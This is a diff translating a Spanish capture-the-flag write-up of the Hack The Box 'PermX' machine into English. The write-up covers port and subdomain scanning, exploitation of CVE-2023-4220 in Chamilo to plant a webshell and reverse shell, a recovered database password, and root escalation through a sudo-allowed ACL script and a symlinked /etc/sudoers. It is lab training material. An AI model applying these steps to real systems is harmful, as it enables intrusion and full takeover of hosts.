@@ -10,7 +10,7 @@ tags:
   - sudo-abuse
 ---
 
-### Herramientas
+### Tools
 
 **Nmap**[^1]
 **Whatweb**[^2]
@@ -20,19 +20,19 @@ tags:
 
 ---
 
-Como siempre, empezamos con un escaneo con **nmap** para saber los puertos que estan abiertos en la maquina
+As always, we start with an **nmap** scan to find out which ports are open on the machine
 
 ```bash
 sudo nmap -sS -p- --open --min-rate 5000 -n -vvv -Pn -oG allPorts 10.129.63.86
 ```
 
-Posteriormente vamos a hacer otro escanoe con **nmap** pero esta vez de los puertos que nos arrojo en escaneo anterior, los puertos estan guardados en el archivo `allPorts`
+Next, we run another **nmap** scan, this time on the ports that the previous scan returned; the ports are stored in the `allPorts` file
 
 ```bash
 sudo nmap -sS -p22,80 -oN portsVersion 10.129.63.86
 ```
 
-Este escaneo nos va a arrojar que version y que servicio esta corriendo en la maquina objetivo
+This scan tells us the version and service running on the target machine
 
 ```java
 # Nmap 7.98 scan initiated Tue Jan 13 18:32:36 2026 as: /usr/lib/nmap/nmap -sCV -p22,80 -oN portsVersion 10.129.61.231
@@ -53,7 +53,7 @@ Service detection performed. Please report any incorrect results at https://nmap
 # Nmap done at Tue Jan 13 18:32:46 2026 -- 1 IP address (1 host up) scanned in 9.80 seconds
 ```
 
-Ya que vemos que hay una pagina en el puerto **80 (http)** podemos hacer un escaneo con **whatweb** para saber que tecnologias esta utilizando, pero antes de hacer esto veo que la pagina nos redirige al el dominio `permx.htb`, este dominio lo tenemos que agregar a **/etc/hosts** para poder acceder a el.
+Since we can see there's a web page on port **80 (http)**, we can run a **whatweb** scan to find out which technologies it's using. But before doing that, I notice the page redirects us to the `permx.htb` domain; we have to add this domain to **/etc/hosts** to access it.
 
 ```bash
 whatweb http://permx.htb --log-verbose=permx.htb
@@ -137,11 +137,11 @@ HTTP Headers:
 	Content-Type: text/html
 ```
 
-No vemos nada interestante, vamos a revisar la pagina con firefox
+We don't see anything interesting, let's review the page with firefox
 
-![Página principal de PermX](/assets/permx/Image1.png)
+![PermX main page](/assets/permx/Image1.png)
 
-Como no encontre nada interestante en la pagina, decidi hacer fuzzing con **gobuster** de directorios para ver si encontraba algo
+Since I didn't find anything interesting on the page, I decided to fuzz directories with **gobuster** to see if I could find anything
 
 ```bash
 gobuster dir -u http://permx.htb -w /usr/share/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-medium.txt -t 200 -o permx.htb
@@ -154,7 +154,7 @@ lib                  (Status: 301) [Size: 304] [--> http://permx.htb/lib/]
 js                   (Status: 301) [Size: 303] [--> http://permx.htb/js/]
 ```
 
-No encontre nada interesante, lo que me quedaba por hacer es fuzzing pero de subdominio, pero esta vez con **wfuzz**
+I didn't find anything interesting, so what was left was subdomain fuzzing, but this time with **wfuzz**
 
 ```bash
 wfuzz -c --hc=302 -t 200 -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-110000.txt -H "Host: FUZZ.permx.htb" -u "http://permx.htb" -f subdomains.permx.htb
@@ -174,18 +174,18 @@ Processed Requests: 82506
 Filtered Requests: 82501
 Requests/sec.: 0
 ```
-Encontre el subdominio **lms**, este tambien lo tenemos que agregar a el archivo **/etc/hosts**, y esto es lo que habia dentro de **http://lms.permx.htb**
+I found the **lms** subdomain; we also have to add this one to the **/etc/hosts** file, and this is what was inside **http://lms.permx.htb**
 
-![Login de Chamilo](/assets/permx/Image2.png)
+![Chamilo login](/assets/permx/Image2.png)
 
-Pues no es nada interesante, solo es un login de chamilo.
+Well, nothing interesting there, it's just a Chamilo login.
 
-Haciendo fuzzing sobre **http://lms.permx.htb** encontre el directorio `documentation` que dentro filtra la version que se esta utilizando de **chamilo** que es **chamilo 1.11**.
+While fuzzing **http://lms.permx.htb** I found the `documentation` directory, which reveals the **chamilo** version being used, which is **Chamilo 1.11**.
 
-![Versión de Chamilo](/assets/permx/Image3.png)
+![Chamilo version](/assets/permx/Image3.png)
 
-Buscando esta version de chamilo encontre que es vulnerable a el [CVE-2023-4220](https://starlabs.sg/advisories/23/23-4220/), para explotar esta vulnerabilidad utilize como referencia este post **https://starlabs.sg/advisories/23/23-4220/**
-y desarrolle un exploit muy simple que sube una **webshell**, para posteriormente enviarme una **revershell**
+Looking for this Chamilo version, I found that it's vulnerable to [CVE-2023-4220](https://starlabs.sg/advisories/23/23-4220/). To exploit this vulnerability I used this post **https://starlabs.sg/advisories/23/23-4220/** as a reference
+and developed a very simple exploit that uploads a **webshell**, and later I'll send myself a **reverse shell**
 
 ```python
 #!/usr/bin/env python3
@@ -287,33 +287,33 @@ if __name__ == '__main__':
     verification(url, webshell_name)
 ```
 
-Y como dije anteriormente, ya con la webshell, me voy a enviar una revershell para poder acceder a la maquina.
+And as I said before, once I had the webshell, I sent myself a reverse shell to get access to the machine.
 
 <video controls>
   <source src="/assets/permx/Video1.mp4" type="video/mp4">
-  Tu navegador no soporta video HTML5.
+  Your browser doesn't support HTML5 video.
 </video>
 
-Estuve buscando un buen rato alguna forma de escalar privilegios y al final encontre una contrasena de una base de datos en este archivo `03F6lY3uXAP2bkW8` y la intente probar para el usuario **mtz**
+I spent a while looking for a way to escalate privileges and in the end I found a database password in this file `03F6lY3uXAP2bkW8` and tried it for the **mtz** user
 
 ```txt
 03F6lY3uXAP2bkW8
 ```
 
-Ya como el usuario **mtz**, lo primero que hice fue un
+As user **mtz**, the first thing I did was run
 
 ```bash
 sudo -l
 ```
 
-Para ver si puedo ejecutar algun programa como otro usuario y encontre esto
+to see if I can run any program as another user, and I found this
 
 ```bash
 User mtz may run the following commands on permx:
     (ALL : ALL) NOPASSWD: /opt/acl.sh
 ```
 
-Ya que vi que podia ejecutar **/opt/acl.sh** como root, el punto era intentar utilizar eso a mi favor para poder escalar privilegios, pero antes tengo que saber como funciona el script
+Since I saw I could run **/opt/acl.sh** as root, the point was to try to use that to my advantage to escalate privileges, but first I have to understand how the script works
 
 ```bash
 #!/bin/bash
@@ -340,9 +340,9 @@ fi
 
 /usr/bin/sudo /usr/bin/setfacl -m u:"$user":"$perm" "$target"
 ```
-Lo que hace este script es que cuando le proporcionamos un archivo, este puede cambiar sus permiso, pero tenemos dos inconvenientes si no esta en nuestro directorio de usuario o sea **/home/mtz** no vamos a poder cambiar su permiso a si mismo si intentamos un **path traversal**.
+What this script does is that when we give it a file, it can change its permissions. But we have two problems: if the file is not in our user directory, i.e. **/home/mtz**, we can't change its permissions on its own, and path traversal is blocked.
 
-Entonces lo que se me ocurre es hacer un link simbolico de **/etc/sudoers** para poder agregar a mtz y que pueda ejecutar sudo sin contrasena
+So what I came up with is creating a symbolic link to **/etc/sudoers** so I can add mtz and allow it to run sudo without a password
 
 ```bash
 mtz ALL=(ALL:ALL) NOPASSWD: ALL
@@ -350,14 +350,14 @@ mtz ALL=(ALL:ALL) NOPASSWD: ALL
 
 <video controls>
   <source src="/assets/permx/Video2.mp4" type="video/mp4">
-  Tu navegador no soporta video HTML5.
+  Your browser doesn't support HTML5 video.
 </video>
 
-Y listo con esto ya tendriamos la maquina PermX terminada
+And that's it, with this we would have the PermX machine done
 
 ---
 
-### Laboratorio
+### Lab
 
 [PermX](https://www.hackthebox.com/machines/permx)
 
